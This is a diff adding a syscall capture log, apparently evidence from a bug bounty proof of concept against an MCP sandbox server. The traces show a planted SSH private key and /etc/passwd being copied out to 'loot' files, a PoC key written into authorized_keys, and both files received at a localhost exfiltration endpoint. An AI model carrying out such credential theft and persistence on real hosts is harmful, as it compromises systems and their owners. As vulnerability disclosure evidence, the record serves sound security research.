@@ -1,0 +1,35 @@
+Syscall-level host access — independent LD_PRELOAD capture
+Captured (UTC): 2026-11-27T22:40:07Z
+Run dir: /tmp/opencode/hardened_run_20261127T223959Z
+MCP server PID: 22868 (cmdline: /home/kali/lab/venv-boxlite/bin/python -u /home/kali/lab/boxlite-mcp/server.py)
+Interceptors: open/open64/openat/openat64, read, write, sendfile, copy_file_range, connect
+Filter: fakehome,authorized_keys,loot,stolen,poc_authorized,passwd
+
+== process identification ==
+22867 cmdline=/home/kali/lab/venv-boxlite/bin/python /home/kali/BugBounty/boxlite-mcp/20261127/221622/pocs/poc_boxlite_mcp.py 
+22868 cmdline=/home/kali/lab/venv-boxlite/bin/python -u /home/kali/lab/boxlite-mcp/server.py 
+
+== server host reads/writes (PID 22868) ==
+22868 open64 path=/tmp/opencode/hardened_run_20261127T223959Z/evidence/fakehome/.ssh/id_rsa flags=0x80000 fd=7
+22868 open64 path=/tmp/stubbox-o42hd1tz/tmp/loot_id_rsa flags=0x80241 fd=8
+22868 copy_file_range in=/tmp/opencode/hardened_run_20261127T223959Z/evidence/fakehome/.ssh/id_rsa out=/tmp/stubbox-o42hd1tz/tmp/loot_id_rsa bytes=152
+22868 open64 path=/etc/passwd flags=0x80000 fd=7
+22868 open64 path=/tmp/stubbox-o42hd1tz/tmp/loot_passwd flags=0x80241 fd=8
+22868 open64 path=/tmp/stubbox-o42hd1tz/tmp/loot_id_rsa flags=0x80000 fd=7
+22868 open64 path=/tmp/opencode/hardened_run_20261127T223959Z/evidence/loot/stolen_id_rsa flags=0x80241 fd=8
+22868 copy_file_range in=/tmp/stubbox-o42hd1tz/tmp/loot_id_rsa out=/tmp/opencode/hardened_run_20261127T223959Z/evidence/loot/stolen_id_rsa bytes=152
+22868 open64 path=/tmp/opencode/hardened_run_20261127T223959Z/evidence/poc_authorized_keys flags=0x80000 fd=7
+22868 copy_file_range in=/tmp/opencode/hardened_run_20261127T223959Z/evidence/poc_authorized_keys out=- bytes=66
+22868 open64 path=/tmp/opencode/hardened_run_20261127T223959Z/evidence/fakehome/.ssh/authorized_keys flags=0x80241 fd=8
+22868 copy_file_range in=- out=/tmp/opencode/hardened_run_20261127T223959Z/evidence/fakehome/.ssh/authorized_keys bytes=66
+22868 open64 path=/tmp/stubbox-o42hd1tz/tmp/loot_passwd flags=0x80000 fd=7
+22868 open64 path=/tmp/opencode/hardened_run_20261127T223959Z/evidence/loot/passwd flags=0x80241 fd=8
+22868 copy_file_range in=/tmp/stubbox-o42hd1tz/tmp/loot_passwd out=/tmp/opencode/hardened_run_20261127T223959Z/evidence/loot/passwd bytes=3522
+
+== exfil channel (client process) ==
+22867 connect dst=127.0.0.1:8899 ret=-1
+22867 connect dst=127.0.0.1:8899 ret=-1
+
+== receiver proof ==
+{"path": "/exfil/id_rsa", "file": "/tmp/opencode/hardened_run_20261127T223959Z/evidence/exfil_received/id_rsa", "size": 152, "sha256": "29fe9c3ba0c2e31dbe49be0f1ff7897ca9b5e6f051b2c3157b9be0b5c378bdd4"}
+{"path": "/exfil/passwd", "file": "/tmp/opencode/hardened_run_20261127T223959Z/evidence/exfil_received/passwd", "size": 3522, "sha256": "3c61cd72f7a5e918a7590318567ade9962d4f8d3c0ec0ad65fdf1a4e375f39c0"}
